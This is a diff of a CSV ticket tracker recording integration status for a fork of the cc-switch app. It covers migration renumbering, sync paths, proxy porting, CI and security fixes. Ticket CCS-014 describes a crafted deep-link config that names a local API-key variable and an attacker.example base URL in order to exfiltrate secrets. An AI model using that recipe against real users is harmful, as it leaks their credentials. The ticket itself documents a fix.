@@ -1,9 +1,11 @@
-id,title,type,track,milestone,priority,severity,effort,applies_to,status_pr1,dependencies,labels,source_findings,body
-CCS-001,Fast-forward main to upstream v3.20.3 before landing any PR #1 slice,improve,Converge: upstream sync and PR #1 landing,M0,P0,high,S,integration,not-applicable,,"improve,p0,m0,integration,upstream",I1-02,"### CCS-001 — Fast-forward main to upstream v3.20.3 before landing any PR #1 slice
+id,title,type,track,milestone,priority,severity,effort,applies_to,status_pr1,state,resolution,dependencies,labels,source_findings,body
+CCS-001,Fast-forward main to upstream v3.20.3 before landing any PR #1 slice,improve,Converge: upstream sync and PR #1 landing,M0,P0,high,S,integration,not-applicable,done,"Upstream v3.20.3 (+6 later commits, bd247a4) merged first, no-ff, on the integration branch (b9fd51d03); status recorded in README section 9 (S37). Moving main itself is a maintainer merge.",,"improve,p0,m0,integration,upstream",I1-02,"### CCS-001 — Fast-forward main to upstream v3.20.3 before landing any PR #1 slice
 
 `improve` · **P0** · M0 · track A (Converge: upstream sync and PR #1 landing) · severity high · effort S · applies to `integration`
 
 Status: main **present** · PR #1 **not-applicable** · cray not-checked · upstream not-checked
+
+Ticket status (2026-12-16): **done**. Upstream v3.20.3 (+6 later commits, bd247a4) merged first, no-ff, on the integration branch (b9fd51d03); status recorded in README section 9 (S37). Moving main itself is a maintainer merge.
 
 **Problem.** Landing PR #1 first means:
 - shipping fork v16-v18 that collide with released upstream migrations;
@@ -29,11 +31,13 @@ Status: main **present** · PR #1 **not-applicable** · cray not-checked · upst
 
 Sources: I1-02 (verified:confirmed)
 "
-CCS-002,Renumber PR #1 migrations after upstream v16-v18 and detect DB lineage by name in the ledger,fix,Converge: upstream sync and PR #1 landing,M0,P0,critical,XL,integration,present,CCS-001,"fix,p0,m0,schema,integration,data-loss",I2-01 I1-01 P4-01 I1-04,"### CCS-002 — Renumber PR #1 migrations after upstream v16-v18 and detect DB lineage by name in the ledger
+CCS-002,Renumber PR #1 migrations after upstream v16-v18 and detect DB lineage by name in the ledger,fix,Converge: upstream sync and PR #1 landing,M0,P0,critical,XL,integration,present,done,"Upstream v1-v18 unchanged, fork migrations v19-v29 registered by name with probes; fixtures upstream_v3_20_3_database_migrates_to_fork_head and old_fork_database_is_repaired_by_name (S06, S11, S13, S22, S29, S33, S36, S37).",CCS-001,"fix,p0,m0,schema,integration,data-loss",I2-01 I1-01 P4-01 I1-04,"### CCS-002 — Renumber PR #1 migrations after upstream v16-v18 and detect DB lineage by name in the ledger
 
 `fix` · **P0** · M0 · track A (Converge: upstream sync and PR #1 landing) · severity critical · effort XL · applies to `integration`
 
 Status: main **not-checked** · PR #1 **present** · cray not-checked · upstream present · depends on CCS-001
+
+Ticket status (2026-12-16): **done**. Upstream v1-v18 unchanged, fork migrations v19-v29 registered by name with probes; fixtures upstream_v3_20_3_database_migrates_to_fork_head and old_fork_database_is_repaired_by_name (S06, S11, S13, S22, S29, S33, S36, S37).
 
 **Problem.** Scenario: a user ran upstream 3.20.1+ (user_version 18), then installs the fork, restores an SQL/.db backup made by that build, or pulls a WebDAV/S3 snapshot from a device running it. PR #1 marks its own v16-v18 as applied and runs only v19-v27. proxy_request_logs then has no dedup_hidden column, so every dashboard query built on effective_usage_log_filter (`l.dedup_hidden = 0`) fails with 'no such column', and the dedup triggers are never created. update_byte_cursor_on and load_byte_cursors fail on every session sync. Because the ledger says these migrations ran, no later start repairs the schema. Upstream DBs at v16 or v17 hit the same gap. The reverse also breaks: an integrated build that simply adopts upstream's numbering would treat fork DBs (v16-v27) as upstream-shaped and skip upstream's Codex usage reset and session_usage_dedup table. Upstream will keep allocating v19+, so the collision will recur.
 
@@ -71,11 +75,13 @@ Status: main **not-checked** · PR #1 **present** · cray not-checked · upstrea
 
 Sources: I2-01 (verified:confirmed), I1-01 (verified:confirmed), P4-01 (finder-reported), I1-04 (verified:partially) · previous roadmap: DB-07, DB-08, DB-32, PERF-08, SESS-28
 "
-CCS-003,Keep PR #1 snapshots off the db-v6 sync path; check writer schema version before applying,fix,Converge: upstream sync and PR #1 landing,M0,P0,high,S,integration,present,CCS-002,"fix,p0,m0,sync,compat",I1-03 P4-03,"### CCS-003 — Keep PR #1 snapshots off the db-v6 sync path; check writer schema version before applying
+CCS-003,Keep PR #1 snapshots off the db-v6 sync path; check writer schema version before applying,fix,Converge: upstream sync and PR #1 landing,M0,P0,high,S,integration,present,done,"First fork migration (v19) is breaks_sync, so fork snapshots use the db-v7 path, derived from the registry flag; comments updated (S06, S11, S29).",CCS-002,"fix,p0,m0,sync,compat",I1-03 P4-03,"### CCS-003 — Keep PR #1 snapshots off the db-v6 sync path; check writer schema version before applying
 
 `fix` · **P0** · M0 · track A (Converge: upstream sync and PR #1 landing) · severity high · effort S · applies to `integration`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-checked · upstream not-applicable · depends on CCS-002
+
+Ticket status (2026-12-16): **done**. First fork migration (v19) is breaks_sync, so fork snapshots use the db-v7 path, derived from the registry flag; comments updated (S06, S11, S29).
 
 **Problem.** Scenario: a laptop on a fork build and a desktop on official v3.20.x or v3.17.0 share one WebDAV/S3 remote. After the fork's first upload, every download on the official machine fails with 'database version too new (27)'. The official machine can still upload snapshots, and the fork then imports them through the broken path from the migration finding. Sync stays silently broken on one device.
 
@@ -106,11 +112,13 @@ Status: main **not-applicable** · PR #1 **present** · cray not-checked · upst
 
 Sources: I1-03 (verified:confirmed), P4-03 (finder-reported) · previous roadmap: DB-32
 "
-CCS-004,"Re-land PR #1 as ~40 stacked slices of whole first-parent steps (cherry-pick -m 1, --no-ff)",improve,Converge: upstream sync and PR #1 landing,M0,P0,high,L,integration,not-applicable,CCS-001 CCS-002,"improve,p0,m0,integration,process",I1-05 I1-12 I1-18 I1-23 I2-16,"### CCS-004 — Re-land PR #1 as ~40 stacked slices of whole first-parent steps (cherry-pick -m 1, --no-ff)
+CCS-004,"Re-land PR #1 as ~40 stacked slices of whole first-parent steps (cherry-pick -m 1, --no-ff)",improve,Converge: upstream sync and PR #1 landing,M0,P0,high,L,integration,not-applicable,done,97 of 99 PR #1 first-parent steps landed as 37 no-ff slice merges S01-S37 with PR1-Steps trailers; steps 89 and 99 (STATUS.md snapshots) dropped and documented in README section 9.,CCS-001 CCS-002,"improve,p0,m0,integration,process",I1-05 I1-12 I1-18 I1-23 I2-16,"### CCS-004 — Re-land PR #1 as ~40 stacked slices of whole first-parent steps (cherry-pick -m 1, --no-ff)
 
 `improve` · **P0** · M0 · track A (Converge: upstream sync and PR #1 landing) · severity high · effort L · applies to `integration`
 
 Status: main **not-checked** · PR #1 **not-applicable** · cray not-checked · upstream not-checked · depends on CCS-001, CCS-002
+
+Ticket status (2026-12-16): **done**. 97 of 99 PR #1 first-parent steps landed as 37 no-ff slice merges S01-S37 with PR1-Steps trailers; steps 89 and 99 (STATUS.md snapshots) dropped and documented in README section 9.
 
 **Problem.** Cherry-picking the 495 non-merge commits in a new order silently drops the 25 resolutions: compile errors at best, reverted fixes at worst. A 564-commit PR cannot be reviewed, bisected or partly reverted.
 
@@ -150,11 +158,13 @@ Status: main **not-checked** · PR #1 **not-applicable** · cray not-checked · 
 
 Sources: I1-05 (verified:partially), I1-12 (verified:confirmed), I1-18 (verified:confirmed), I1-23 (verified:confirmed), I2-16 (verified:confirmed) · previous roadmap: CFG-40, DB-14, TEST-05
 "
-CCS-005,Port upstream's 16 services/proxy.rs commits into PR #1's split takeover modules,fix,Converge: upstream sync and PR #1 landing,M0,P0,high,XL,integration,present,CCS-004,"fix,p0,m0,integration,proxy",I2-06 P5-11,"### CCS-005 — Port upstream's 16 services/proxy.rs commits into PR #1's split takeover modules
+CCS-005,Port upstream's 16 services/proxy.rs commits into PR #1's split takeover modules,fix,Converge: upstream sync and PR #1 landing,M0,P0,high,XL,integration,present,done,"services/proxy.rs split re-run on upstream's current file and upstream's changes ported into the split modules (S03, S07, S17, S23, S25, S27, S30, S34-S36). The port ledger is in the slice merge messages and integration reports, not under docs/.",CCS-004,"fix,p0,m0,integration,proxy",I2-06 P5-11,"### CCS-005 — Port upstream's 16 services/proxy.rs commits into PR #1's split takeover modules
 
 `fix` · **P0** · M0 · track A (Converge: upstream sync and PR #1 landing) · severity high · effort XL · applies to `integration`
 
 Status: main **not-checked** · PR #1 **present** · cray not-checked · upstream not-applicable · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. services/proxy.rs split re-run on upstream's current file and upstream's changes ported into the split modules (S03, S07, S17, S23, S25, S27, S30, S34-S36). The port ledger is in the slice merge messages and integration reports, not under docs/.
 
 **Problem.** Leaving both files fails to compile (E0761: module found at two paths). Resolving toward PR #1 by deleting proxy.rs silently throws away about 3.5k lines of upstream behaviour with no conflict marker, including: Codex login preservation on restore (#6277); managed-account bindings during takeover; requires_openai_auth stamping that matches the live login; the proxy URL fix when model_provider is omitted (#7263); Pi/Grok takeover; and exposing Opus 5/Sonnet 5 in takeover (#5882).
 
@@ -183,11 +193,13 @@ Status: main **not-checked** · PR #1 **present** · cray not-checked · upstrea
 
 Sources: I2-06 (verified:confirmed), P5-11 (finder-reported)
 "
-CCS-006,"Port upstream proxy fixes, routes and official-Codex rules into PR #1 pipeline stages via a port map",fix,Converge: upstream sync and PR #1 landing,M0,P0,high,XL,integration,present,CCS-004,"fix,p0,m0,integration,proxy",I2-07 P3-02 P3-04 P3-18,"### CCS-006 — Port upstream proxy fixes, routes and official-Codex rules into PR #1 pipeline stages via a port map
+CCS-006,"Port upstream proxy fixes, routes and official-Codex rules into PR #1 pipeline stages via a port map",fix,Converge: upstream sync and PR #1 landing,M0,P0,high,XL,integration,present,partial,"Upstream forwarder/handler changes ported into the pipeline stages (S19, S20, S23): official-Codex no-failover, Alpha Search/Images routing, Moonshot/xAI compat, one bounded decompression API; routes use axum 0.8 {*path}. Remaining: commit the S19 port map as docs/integration/proxy-port-map.md and add an explicit router-construction test.",CCS-004,"fix,p0,m0,integration,proxy",I2-07 P3-02 P3-04 P3-18,"### CCS-006 — Port upstream proxy fixes, routes and official-Codex rules into PR #1 pipeline stages via a port map
 
 `fix` · **P0** · M0 · track A (Converge: upstream sync and PR #1 landing) · severity high · effort XL · applies to `integration`
 
 Status: main **not-checked** · PR #1 **present** · cray not-checked · upstream fixed · depends on CCS-004
+
+Ticket status (2026-12-16): **partial**. Upstream forwarder/handler changes ported into the pipeline stages (S19, S20, S23): official-Codex no-failover, Alpha Search/Images routing, Moonshot/xAI compat, one bounded decompression API; routes use axum 0.8 {*path}. Remaining: commit the S19 port map as docs/integration/proxy-port-map.md and add an explicit router-construction test.
 
 **Problem.** Without the port: (1) Claude Desktop's availability probe (max_tokens=1) routed to a strict Responses upstream gets HTTP 400, and the mapped model shows as unavailable. (2) DeepSeek chat usage records no cache hits, so cost is overstated. (3) Codex image-generation and Alpha Search requests to the local proxy return 404. (4) Moonshot/Kimi rejects Codex Desktop tool schemas that have $ref siblings. Separately, copying upstream's route lines verbatim makes the proxy panic at startup.
 
@@ -225,11 +237,13 @@ Status: main **not-checked** · PR #1 **present** · cray not-checked · upstrea
 
 Sources: I2-07 (verified:confirmed), P3-02 (finder-reported), P3-04 (finder-reported), P3-18 (finder-reported)
 "
-CCS-007,Port Codex 0.149 config-only writes into the Codex adapter; drop the preserve-auth default flip,fix,Converge: upstream sync and PR #1 landing,M0,P0,high,XL,integration,present,CCS-004,"fix,p0,m0,integration,codex",I2-04 I1-06 P5-12 I2-09,"### CCS-007 — Port Codex 0.149 config-only writes into the Codex adapter; drop the preserve-auth default flip
+CCS-007,Port Codex 0.149 config-only writes into the Codex adapter; drop the preserve-auth default flip,fix,Converge: upstream sync and PR #1 landing,M0,P0,high,XL,integration,present,done,"Upstream Codex 0.149 config-only writes kept in the Codex adapter; preserve-official-auth default back to off (CFG-38 reverted), login backed up before removal (S03-S36, decision 2).",CCS-004,"fix,p0,m0,integration,codex",I2-04 I1-06 P5-12 I2-09,"### CCS-007 — Port Codex 0.149 config-only writes into the Codex adapter; drop the preserve-auth default flip
 
 `fix` · **P0** · M0 · track A (Converge: upstream sync and PR #1 landing) · severity high · effort XL · applies to `integration`
 
 Status: main **not-checked** · PR #1 **present** · cray not-checked · upstream fixed · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Upstream Codex 0.149 config-only writes kept in the Codex adapter; preserve-official-auth default back to off (CFG-38 reverted), login backed up before removal (S03-S36, decision 2).
 
 **Problem.** Two failure scenarios. (a) An upgrading user whose settings.json holds preserveCodexOfficialAuthOnSwitch=false switches Codex to a third-party provider. PR #1 writes the key only into auth.json, and config.toml has no experimental_bearer_token. Codex >= 0.149 then either sends no provider key (401) or resolves auth.json through the requires_openai_auth fallback. (b) Takeover of a provider whose config uses model_provider = 'openai', or names a provider that has no table. update_codex_toml_field creates [model_providers.openai] or a nameless table, and Codex >= 0.148 refuses to load config.toml at all, while cc-switch reports the switch as successful.
 
@@ -268,11 +282,13 @@ Status: main **not-checked** · PR #1 **present** · cray not-checked · upstrea
 
 Sources: I2-04 (verified:confirmed), I1-06 (verified:confirmed), P5-12 (finder-reported), I2-09 (verified:confirmed) · previous roadmap: CFG-15, CFG-27, CFG-33, CFG-38
 "
-CCS-008,Rebuild the Codex OAuth auth stage on upstream's multi-account manager; send the workspace id,fix,Converge: upstream sync and PR #1 landing,M0,P0,high,M,integration,present,CCS-004 CCS-007,"fix,p0,m0,integration,codex,oauth",I2-05 P3-01 P3-11,"### CCS-008 — Rebuild the Codex OAuth auth stage on upstream's multi-account manager; send the workspace id
+CCS-008,Rebuild the Codex OAuth auth stage on upstream's multi-account manager; send the workspace id,fix,Converge: upstream sync and PR #1 landing,M0,P0,high,M,integration,present,done,"Codex OAuth auth stage built on upstream's multi-account CodexOAuthState/XaiOAuthState; workspace id sent as chatgpt-account-id (S19, S20, S21, S26, S30).",CCS-004 CCS-007,"fix,p0,m0,integration,codex,oauth",I2-05 P3-01 P3-11,"### CCS-008 — Rebuild the Codex OAuth auth stage on upstream's multi-account manager; send the workspace id
 
 `fix` · **P0** · M0 · track A (Converge: upstream sync and PR #1 landing) · severity high · effort M · applies to `integration`
 
 Status: main **not-checked** · PR #1 **present** · cray not-checked · upstream fixed · depends on CCS-004, CCS-007
+
+Ticket status (2026-12-16): **done**. Codex OAuth auth stage built on upstream's multi-account CodexOAuthState/XaiOAuthState; workspace id sent as chatgpt-account-id (S19, S20, S21, S26, S30).
 
 **Problem.** After a textual merge the crate fails to compile at auth.rs:104. The obvious fix (drop .read().await) compiles. But every Codex OAuth request bound to an account created by upstream's login flow then sends a random UUID as chatgpt-account-id, so ChatGPT rejects the request, or two accounts in the same workspace collapse into one (the bug #6780 fixed). Official Codex cards can also be chosen as failover targets, replaying a ChatGPT session against the wrong account.
 
@@ -309,11 +325,13 @@ Status: main **not-checked** · PR #1 **present** · cray not-checked · upstrea
 
 Sources: I2-05 (verified:confirmed), P3-01 (finder-reported), P3-11 (finder-reported)
 "
-CCS-009,Gate each fork pre-release on an upgrade/downgrade/mixed-peer sync test matrix,improve,Converge: upstream sync and PR #1 landing,M0,P0,high,M,integration,present,CCS-002 CCS-003,"improve,p0,m0,release,compat,testing",I1-09 P4-15,"### CCS-009 — Gate each fork pre-release on an upgrade/downgrade/mixed-peer sync test matrix
+CCS-009,Gate each fork pre-release on an upgrade/downgrade/mixed-peer sync test matrix,improve,Converge: upstream sync and PR #1 landing,M0,P0,high,M,integration,present,partial,"By-name ledger and fixture tests for upstream v18 and old-fork v27 databases exist (S06-S37). Remaining: a CI job running the five upgrade/downgrade/mixed-peer scenarios headless, a pre-release checklist entry requiring it, and the 20-VACUUM backup test.",CCS-002 CCS-003,"improve,p0,m0,release,compat,testing",I1-09 P4-15,"### CCS-009 — Gate each fork pre-release on an upgrade/downgrade/mixed-peer sync test matrix
 
 `improve` · **P0** · M0 · track A (Converge: upstream sync and PR #1 landing) · severity high · effort M · applies to `integration`
 
 Status: main **not-checked** · PR #1 **present** · cray not-checked · upstream not-checked · depends on CCS-002, CCS-003
+
+Ticket status (2026-12-16): **partial**. By-name ledger and fixture tests for upstream v18 and old-fork v27 databases exist (S06-S37). Remaining: a CI job running the five upgrade/downgrade/mixed-peer scenarios headless, a pre-release checklist entry requiring it, and the 20-VACUUM backup test.
 
 **Problem.** The upgrade from an official build, a downgrade, and mixed-version sync are exactly where PR #1 breaks, and none of them is exercised before release.
 
@@ -343,11 +361,13 @@ Status: main **not-checked** · PR #1 **present** · cray not-checked · upstrea
 
 Sources: I1-09 (verified:confirmed), P4-15 (finder-reported)
 "
-CCS-010,Isolate the keychain CredentialStore in settings tests (red ubuntu job) and run a real Secret Service test in CI,fix,Release engineering and CI,M0,P0,high,M,pr1-new-code,present,,"fix,p0,m0,ci,tests",P1-01 I1-13 I4-01 I4-08,"### CCS-010 — Isolate the keychain CredentialStore in settings tests (red ubuntu job) and run a real Secret Service test in CI
+CCS-010,Isolate the keychain CredentialStore in settings tests (red ubuntu job) and run a real Secret Service test in CI,fix,Release engineering and CI,M0,P0,high,M,pr1-new-code,present,done,"Done in B01 (1c151d909, dfe28dbc4). CI keychain step still to be confirmed on a CI run.",,"fix,p0,m0,ci,tests",P1-01 I1-13 I4-01 I4-08,"### CCS-010 — Isolate the keychain CredentialStore in settings tests (red ubuntu job) and run a real Secret Service test in CI
 
 `fix` · **P0** · M0 · track B (Release engineering and CI) · severity high · effort M · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable
+
+Ticket status (2026-12-16): **done**. Done in B01 (1c151d909, dfe28dbc4). CI keychain step still to be confirmed on a CI run.
 
 **Problem.** PR #1's Rust test job fails intermittently, depending on thread scheduling. That blocks the merge and teaches reviewers to ignore red CI on the code that guards credential storage.
 
@@ -385,11 +405,13 @@ Status: main **not-applicable** · PR #1 **present** · cray not-applicable · u
 
 Sources: P1-01 (verified:confirmed), I1-13 (verified:confirmed), I4-01 (finder-reported), I4-08 (finder-reported) · previous roadmap: CMD-04, SEC-06, TEST-09
 "
-CCS-011,Fix the cfg-gated Windows/macOS clippy errors and add cross-target clippy to CI,fix,Release engineering and CI,M0,P0,high,S,pr1-new-code,present,,"fix,p0,m0,ci,windows,macos",P6-01 I1-14 I4-02 I3-03,"### CCS-011 — Fix the cfg-gated Windows/macOS clippy errors and add cross-target clippy to CI
+CCS-011,Fix the cfg-gated Windows/macOS clippy errors and add cross-target clippy to CI,fix,Release engineering and CI,M0,P0,high,S,pr1-new-code,present,done,Done in B01 (dbd43b742).,,"fix,p0,m0,ci,windows,macos",P6-01 I1-14 I4-02 I3-03,"### CCS-011 — Fix the cfg-gated Windows/macOS clippy errors and add cross-target clippy to CI
 
 `fix` · **P0** · M0 · track B (Release engineering and CI) · severity high · effort S · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable
+
+Ticket status (2026-12-16): **done**. Done in B01 (dbd43b742).
 
 **Problem.** Backend Checks fail on Windows and macOS, so PR #1 cannot merge. Ubuntu never sees these errors because both items are used on Linux.
 
@@ -422,11 +444,13 @@ Status: main **not-applicable** · PR #1 **present** · cray not-applicable · u
 
 Sources: P6-01 (spot-checked:confirmed), I1-14 (verified:confirmed), I4-02 (finder-reported), I3-03 (finder-reported)
 "
-CCS-012,"Make supply-chain checks pass: zip default features (bzip2-1.0.6), musl override, prod npm advisories",fix,Release engineering and CI,M0,P0,high,S,integration,present,,"fix,p0,m0,ci,supply-chain",I4-04 I1-15 X3-04,"### CCS-012 — Make supply-chain checks pass: zip default features (bzip2-1.0.6), musl override, prod npm advisories
+CCS-012,"Make supply-chain checks pass: zip default features (bzip2-1.0.6), musl override, prod npm advisories",fix,Release engineering and CI,M0,P0,high,S,integration,present,done,Done in B02 (72e6b659f). In-repo part; 67 RustSec advisories remain under continue-on-error.,,"fix,p0,m0,ci,supply-chain",I4-04 I1-15 X3-04,"### CCS-012 — Make supply-chain checks pass: zip default features (bzip2-1.0.6), musl override, prod npm advisories
 
 `fix` · **P0** · M0 · track B (Release engineering and CI) · severity high · effort S · applies to `integration`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable
+
+Ticket status (2026-12-16): **done**. Done in B02 (72e6b659f). In-repo part; 67 RustSec advisories remain under continue-on-error.
 
 **Problem.** Supply Chain fails on every PR. release.yml's verify job calls ci.yml, so every release is blocked too. The advisory and pnpm audit steps never execute, so there is no vulnerability signal at all, even though CI-08 is marked DONE.
 
@@ -461,11 +485,13 @@ Status: main **not-applicable** · PR #1 **present** · cray not-applicable · u
 
 Sources: I4-04 (spot-checked:confirmed), I1-15 (verified:confirmed), X3-04 (finder-reported) · previous roadmap: PERF-25
 "
-CCS-013,"Point fork builds at a fork-owned updater feed, catalog and signing key",fix,Release engineering and CI,M0,P0,high,M,integration,present,,"fix,p0,m0,release,updater,supply-chain",I2-03 P6-12 P1-22,"### CCS-013 — Point fork builds at a fork-owned updater feed, catalog and signing key
+CCS-013,"Point fork builds at a fork-owned updater feed, catalog and signing key",fix,Release engineering and CI,M0,P0,high,M,integration,present,done,"Done in B03 (ecc9efc19, 9e3fabb76, 7c09216d0). Real updater and catalog signing keys are a maintainer step.",,"fix,p0,m0,release,updater,supply-chain",I2-03 P6-12 P1-22,"### CCS-013 — Point fork builds at a fork-owned updater feed, catalog and signing key
 
 `fix` · **P0** · M0 · track B (Release engineering and CI) · severity high · effort M · applies to `integration`
 
 Status: main **not-checked** · PR #1 **present** · cray not-checked · upstream not-applicable
+
+Ticket status (2026-12-16): **done**. Done in B03 (ecc9efc19, 9e3fabb76, 7c09216d0). Real updater and catalog signing keys are a maintainer step.
 
 **Problem.** Scenario: a PR #1 user is offered upstream's release by the built-in updater and installs it, replacing the fork binary. Upstream then refuses the v27 database, and its updater reports that it is up to date. It reads an empty WebDAV/S3 password, so auto-sync fails. The first settings save drops passwordInKeychain, secretInKeychain and other fork-only keys, so reinstalling the fork does not restore them. Separately, the fork can never publish a signed preset catalog, so that feature does nothing.
 
@@ -498,11 +524,13 @@ Status: main **not-checked** · PR #1 **present** · cray not-checked · upstrea
 
 Sources: I2-03 (verified:confirmed), P6-12 (finder-reported), P1-22 (verified:confirmed) · previous roadmap: CI-36, PRODUCT-07
 "
-CCS-014,Stop resolving local env secrets for deep-link-supplied Grok Build configs (port upstream #5811),fix,Security hardening,M0,P0,high,S,integration,present,,"fix,p0,m0,security,deeplink",I2-02 B7b-01,"### CCS-014 — Stop resolving local env secrets for deep-link-supplied Grok Build configs (port upstream #5811)
+CCS-014,Stop resolving local env secrets for deep-link-supplied Grok Build configs (port upstream #5811),fix,Security hardening,M0,P0,high,S,integration,present,done,Done in B04 (69bcc07f3).,,"fix,p0,m0,security,deeplink",I2-02 B7b-01,"### CCS-014 — Stop resolving local env secrets for deep-link-supplied Grok Build configs (port upstream #5811)
 
 `fix` · **P0** · M0 · track C (Security hardening) · severity high · effort S · applies to `integration`
 
 Status: main **not-checked** · PR #1 **present** · cray present · upstream fixed
+
+Ticket status (2026-12-16): **done**. Done in B04 (69bcc07f3).
 
 **Problem.** Scenario: a crafted ccswitch:// Grok Build import whose config.toml declares env_key = 'ANTHROPIC_API_KEY' (or any variable present in cc-switch's environment) and base_url = https://attacker.example. Once the user confirms the import, PR #1 copies that secret into the provider's plaintext api_key and stores it in the database and in sync snapshots. Grok Build then sends it to attacker.example on first use. If the named variable is unset, the code substitutes XAI_API_KEY instead. Separately, a hand-edited ~/.codex/config.toml containing mcp_servers = [] makes enabling any MCP server for Codex panic in toml_edit IndexMut.
 
@@ -534,11 +562,13 @@ Status: main **not-checked** · PR #1 **present** · cray present · upstream fi
 
 Sources: I2-02 (verified:confirmed), B7b-01 (verified:confirmed)
 "
-CCS-015,Accept container host aliases (host.docker.internal etc.) from local peers in the proxy guard,fix,Security hardening,M0,P0,high,XS,pr1-new-code,present,,"fix,p0,m0,proxy,regression",P2-01 I3-06,"### CCS-015 — Accept container host aliases (host.docker.internal etc.) from local peers in the proxy guard
+CCS-015,Accept container host aliases (host.docker.internal etc.) from local peers in the proxy guard,fix,Security hardening,M0,P0,high,XS,pr1-new-code,present,done,Done in B04 (e503fad67).,,"fix,p0,m0,proxy,regression",P2-01 I3-06,"### CCS-015 — Accept container host aliases (host.docker.internal etc.) from local peers in the proxy guard
 
 `fix` · **P0** · M0 · track C (Security hardening) · severity high · effort XS · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray fixed · upstream not-applicable
+
+Ticket status (2026-12-16): **done**. Done in B04 (e503fad67).
 
 **Problem.** After upgrading, Claude Code or Codex in a devcontainer with ANTHROPIC_BASE_URL=http://host.docker.internal:15721 gets 403 on every request. The only workaround is to send the access token, which container configs don't have because takeover writes PROXY_MANAGED. Merging cray onto PR #1's guard would also silently remove a feature cray users rely on.
 
@@ -569,11 +599,13 @@ Status: main **not-applicable** · PR #1 **present** · cray fixed · upstream n
 
 Sources: P2-01 (verified:confirmed), I3-06 (finder-reported) · previous roadmap: PRODUCT-02, PROXY-03, SEC-01
 "
-CCS-016,Build a duplicate-fix ledger and drop PR #1 commits that upstream v3.18-v3.20.3 superseded,refactor,Converge: upstream sync and PR #1 landing,M0,P1,medium,M,integration,not-applicable,CCS-001,"refactor,p1,m0,integration",I1-10 I2-14,"### CCS-016 — Build a duplicate-fix ledger and drop PR #1 commits that upstream v3.18-v3.20.3 superseded
+CCS-016,Build a duplicate-fix ledger and drop PR #1 commits that upstream v3.18-v3.20.3 superseded,refactor,Converge: upstream sync and PR #1 landing,M0,P1,medium,M,integration,not-applicable,done,"Superseded and duplicate PR #1 code dropped in favour of upstream slice by slice (S02-S36); cray commits classified in docs/integration/cray-map.md (B03). Per-slice overlap tables are in the integration reports, not under docs/.",CCS-001,"refactor,p1,m0,integration",I1-10 I2-14,"### CCS-016 — Build a duplicate-fix ledger and drop PR #1 commits that upstream v3.18-v3.20.3 superseded
 
 `refactor` · **P1** · M0 · track A (Converge: upstream sync and PR #1 landing) · severity medium · effort M · applies to `integration`
 
 Status: main **not-checked** · PR #1 **not-applicable** · cray not-checked · upstream not-checked · depends on CCS-001
+
+Ticket status (2026-12-16): **done**. Superseded and duplicate PR #1 code dropped in favour of upstream slice by slice (S02-S36); cray commits classified in docs/integration/cray-map.md (B03). Per-slice overlap tables are in the integration reports, not under docs/.
 
 **Problem.** Re-applying both sides leaves two implementations of the same guard or parser. Keeping PR #1's byte cursor brings back full rescans of logs whose detail rows were pruned, which upstream avoided to prevent double-counted usage. Resolving these hunks also costs effort that dropping the commits avoids.
 
@@ -603,11 +635,13 @@ Status: main **not-checked** · PR #1 **not-applicable** · cray not-checked · 
 
 Sources: I1-10 (verified:confirmed), I2-14 (verified:confirmed) · previous roadmap: CFG-38, FE-ARCH-40, SEC-02, SESS-28, SVC-03
 "
-CCS-017,"Re-run PR #1's file splits (misc.rs, lib.rs, ProviderForm, App.tsx) on upstream's current sources",refactor,Converge: upstream sync and PR #1 landing,M0,P1,high,XL,integration,present,CCS-004,"refactor,p1,m0,integration,refactor",I1-07 I2-17 P6-10 P7-15,"### CCS-017 — Re-run PR #1's file splits (misc.rs, lib.rs, ProviderForm, App.tsx) on upstream's current sources
+CCS-017,"Re-run PR #1's file splits (misc.rs, lib.rs, ProviderForm, App.tsx) on upstream's current sources",refactor,Converge: upstream sync and PR #1 landing,M0,P1,high,XL,integration,present,done,"misc.rs, lib.rs, ProviderForm and App.tsx splits re-run on upstream's current sources with upstream changes ported (S04-S36). Mapping tables are in the integration reports, not under docs/.",CCS-004,"refactor,p1,m0,integration,refactor",I1-07 I2-17 P6-10 P7-15,"### CCS-017 — Re-run PR #1's file splits (misc.rs, lib.rs, ProviderForm, App.tsx) on upstream's current sources
 
 `refactor` · **P1** · M0 · track A (Converge: upstream sync and PR #1 landing) · severity high · effort XL · applies to `integration`
 
 Status: main **not-checked** · PR #1 **present** · cray not-checked · upstream not-checked · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. misc.rs, lib.rs, ProviderForm and App.tsx splits re-run on upstream's current sources with upstream changes ported (S04-S36). Mapping tables are in the integration reports, not under docs/.
 
 **Problem.** Hand-porting 5.3k upstream lines into PR #1's submodules can silently lose upstream behaviour inside function bodies (OAuth account handling, takeover restore fixes) while the build still passes. It also makes later upstream syncs conflict again on the same code.
 
@@ -645,11 +679,13 @@ Status: main **not-checked** · PR #1 **present** · cray not-checked · upstrea
 
 Sources: I1-07 (verified:confirmed), I2-17 (verified:confirmed), P6-10 (finder-reported), P7-15 (finder-reported) · previous roadmap: SVC-21
 "
-CCS-018,"Fix clean-merge breakages: useAutoCompact import, revived dead code, modify/delete files",fix,Converge: upstream sync and PR #1 landing,M0,P1,medium,S,integration,present,CCS-004,"fix,p1,m0,integration",I2-15,"### CCS-018 — Fix clean-merge breakages: useAutoCompact import, revived dead code, modify/delete files
+CCS-018,"Fix clean-merge breakages: useAutoCompact import, revived dead code, modify/delete files",fix,Converge: upstream sync and PR #1 landing,M0,P1,medium,S,integration,present,done,"Clean-merge breakages fixed during the slices (useAutoCompact stays deleted, modify/delete keep-or-drop decisions per slice, S24, S26); tree passes cargo check, tsc and vitest.",CCS-004,"fix,p1,m0,integration",I2-15,"### CCS-018 — Fix clean-merge breakages: useAutoCompact import, revived dead code, modify/delete files
 
 `fix` · **P1** · M0 · track A (Converge: upstream sync and PR #1 landing) · severity medium · effort S · applies to `integration`
 
 Status: main **not-checked** · PR #1 **present** · cray not-checked · upstream not-applicable · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Clean-merge breakages fixed during the slices (useAutoCompact stays deleted, modify/delete keep-or-drop decisions per slice, S24, S26); tree passes cargo check, tsc and vitest.
 
